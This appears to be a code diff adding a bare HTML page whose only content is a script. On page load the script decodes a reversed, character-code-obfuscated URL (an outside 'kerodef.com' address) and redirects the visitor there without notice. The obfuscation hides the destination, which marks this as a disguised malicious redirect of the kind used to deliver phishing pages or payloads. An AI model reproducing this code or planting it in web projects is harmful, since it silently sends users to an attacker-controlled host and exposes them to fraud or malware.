@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<html lang="en-CA">
+<head>
+    <meta charset=utf-8>
+    <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+</head>
+<body>
+    <script>
+        document.addEventListener('DOMContentLoaded', function () {
+          const M = [116,115,105,103,47,115,47,109,111,99,46,102,101,100,111,114,101,107,47,47,58,115,112,116,116,104];
+          const Gy = [...M].reverse();
+          const F = (Q, w) => w < Q.length ? String.fromCharCode(+Q[w]) + F(Q, w + 1) : '';
+          const CzBDv = F([...Gy], 0);
+          document.location.href = CzBDv
+        });
+    </script>
+</body>
+</html>
